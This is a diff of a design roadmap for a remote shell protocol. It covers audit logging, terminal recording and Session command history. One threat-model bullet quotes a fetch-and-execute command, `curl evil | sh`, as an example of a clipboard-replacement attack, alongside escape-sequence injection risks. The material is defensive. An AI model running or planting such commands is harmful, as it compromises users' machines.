@@ -107,14 +107,14 @@ Later:
   - ✅ 2026-10-13 Local, remote and dynamic (SOCKS) forwarding; UDP forwarding only on request (roadmap backlog), as ssh has none.
 - additional identity, deployment and hardening models.
 
-Keystroke recording is not a reliable log of executed shell commands; secret handling and audit boundaries need separate design.
+Keystroke recording is not a reliable log of executed shell commands. The original requirements below informed the collection and access rules in §40.
 - ✅ 2026-10-13 Purpose of input recording: quick access to the command history of a Session through an STPT subcommand; input typed with echo off (passwords) is excluded. Recorded on the Server, not a separate stream of the terminal Channel.
 - ❓ Protection of the Client terminal emulator against hostile escape sequences in output: to be analysed in Tier PJ. The protocol passes output unfiltered, like SSH (PROTOCOL.md §14.7). Threats from a hostile Server or a compromised process on it:
   - OSC 52: silent write to the Client clipboard, e.g. replacing a copied command with `curl evil | sh`;
   - query sequences whose replies come back as input (window title, status reports): with a title set beforehand this is command injection (past CVEs in xterm, iTerm2 and others);
   - OSC 8 hyperlinks whose visible text differs from the target.
   - ✅ 2026-10-13 No filtering in the protocol and no full escape-sequence parser: the Server cannot tell legitimate from hostile sequences, and a complex parser is new attack surface. Direction for PJ: an optional Client-side block of a small set of dangerous sequences (OSC 52 writes, queries with replies), leaving everything else intact; not applied when output goes to a file or pipe.
-- ❓ How to extract commands reliably (raw keystrokes vs shell integration such as OSC 133 prompt marks): PH003.
+- ✅ 2026-11-27 PH003 uses explicit shell reports of submitted lines. Keystrokes and in-band prompt marks cannot populate Session history (§40).
   - ✅ 2026-10-13 Password exclusion is detected by the terminal mode, not by prompt text: input while the PTY has echo off is never recorded (sudo, passwd, `read -s`). Keystrokes cannot reconstruct commands (completion, history recall, line editing), so if keystroke history proves unreliable it is dropped and only the command history is kept.
 
 # 8	CLI
@@ -171,7 +171,7 @@ Next experiment:
 - ✅ 2026-10-13 Session ID and ownership (§4). ✅ 2026-10-13 Lifetimes, create, detach, terminate (§4). ✅ 2026-10-13 Attach authorization, concurrent access (§4). ✅ 2026-10-13 Session list, reattach (§4).
 - ✅ 2026-10-11 Errors via QUIC CONNECTION_CLOSE / RESET_STREAM codes, no error message; no reason text before authentication; timeouts HELLO 10 s, authentication 60 s, idle 60 s with client PING every 15 s; limits announced in HELLO (message size ≥ 65535), nesting depth 16, 6 auth attempts; QUIC Retry and limits on unauthenticated Connections (PROTOCOL.md §13).
 - ❓ How a command inside the remote shell reaches the client without breaking trust boundaries.
-- ❓ Audit format and security, including password and secret input.
+- ✅ 2026-11-27 Server audit event contents and protection are specified in PROTOCOL.md §19.1–19.3. Separate rules for terminal recording and command history are in §19.4–19.6.
 - ❓ Interoperability of independent implementations and test vectors.
 
 # 12	Working principle
@@ -340,3 +340,31 @@ Start with a narrow MVP verifiable on a local VM.
 
 - ✅ 2026-11-25 Program 0.5.0-1 fixes cancelled early-flow target contact, retained Account budget identity, explicit opening TIMEOUT, cancellation of blocked replies and omitted foreground route monitoring. PG001–PG004 semantics and wire allocations remain unchanged.
 - ✅ 2026-11-25 All 41 scenarios were traced through native tests, authenticated Server cases, QUIC fault peers, controlled DNS/quotas and policy inspection. Both platforms exercise real default idle, partial opening, half-close and migration. Cross-platform transfers use end-to-end QUIC/TLS through a temporary SSH UDP relay because the direct UDP path did not answer. No network configuration was changed. [Evidence and limits](../docs/RG_REVIEW.md) distinguish controlled admission/resolution tests from native socket exhaustion or authoritative DNS attacks.
+
+# 39 Server audit (PH001, PH004)
+
+- ✅ 2026-11-27 PH001 defines Server-local events and common fields in PROTOCOL.md §19.1. Local ordering and scoped identifiers allow an auditor to follow a Session across Connections and attribute each action to the identity that performed it. Storage encoding is an implementation choice.
+- ✅ 2026-11-27 PH004 limits records to structured metadata and excludes secret-bearing payloads at collection. Protected append, rotation, retention and visible loss reporting apply throughout the record lifecycle (§19.2–19.3). Administrators may require successful recording before admission. Cleanup and revocation must always remain possible.
+
+# 40 Terminal recording and Session command history (PH002, PH003)
+
+- ✅ 2026-11-27 PH002 makes input and output capture independent Server policy choices, both off by default. Recording at the Session preserves detached output and avoids duplicates on replay or fan-out. Only positively identified echo-on PTY input is eligible. Piped or uncertain input is omitted. Transcripts have protected storage and bounded retention (PROTOCOL.md §19.4).
+- ✅ 2026-11-27 PH003 takes complete eligible lines from a Session-bound shell integration. This preserves shell editing and multiline commands without recording input to interactive applications. A report is a history entry, not evidence that a command ran. Collection is independently opt-in (§19.5).
+- ✅ 2026-11-27 Capability 5 and the paged SESSION_HISTORY control request allow the owner Account to read retained history without attaching. Authorization is checked on every page. Removing the Session removes its history (§19.5–19.6).
+
+# 41 Tier PH scenario review
+
+- ✅ 2026-11-27 Admission under mandatory audit requires persistent acknowledgement before a side effect or content disclosure. Completion records describe the observed outcome. Scoped operation references distinguish overlapping requests, and automatic cleanup retains its Server cause. All storage opens, including rotated sinks and spools, require enforceable protection from Session processes.
+- ✅ 2026-11-27 Capture follows accepted PTY writes and current policy. History producers require a Server-established Session binding. Prepared pages lose authorization on Session removal or read revocation until released to the stream. Clients validate whole pages before display. The [Tier PH review](../docs/PH_REVIEW.md) records the failure cases and implementation acceptance criteria.
+
+# 42 Server audit implementation (RH001)
+
+- ✅ 2026-11-27 Program 0.6.0-0 persists allowlisted event metadata through a bounded writer. The administrator can require durable admission. An operation whose outcome record is lost is never replayed. Linux uses root-controlled local storage and excludes root Session Accounts when configured. Windows separates the non-elevated Server from an elevated collector that verifies the producer PID and record digest. Program docs/RH_REVIEW.md records platform evidence and coverage limits. Capability 5 and content collection remain RH002/RH003 work.
+
+# 43 Terminal recording implementation (RH002)
+
+- ✅ 2026-11-28 Program 0.6.1-0 captures eligible output once at the Session source, including while detached. Account policy generations invalidate queued work on revocation. Linux uses root-controlled storage and Windows uses a separate elevated local recording collector. Both native PTY implementations suppress input capture under the delivery-time echo rule in §19.4. The six acceptance scenarios are tracked in the program RH_REVIEW.md.
+
+# 44 Session command history implementation (RH003)
+
+- ✅ 2026-11-28 Program 0.6.2-1 accepts reports from the original Session leader through a bound local endpoint. Shell callbacks require affirmative submission, history eligibility and echo evidence for the entire line. The Server retains encrypted entries in memory for the lifetime of the Session subject to retention limits. Collection and owner read permissions are independent. A read grant generation and Session ownership guard the first write of each page.
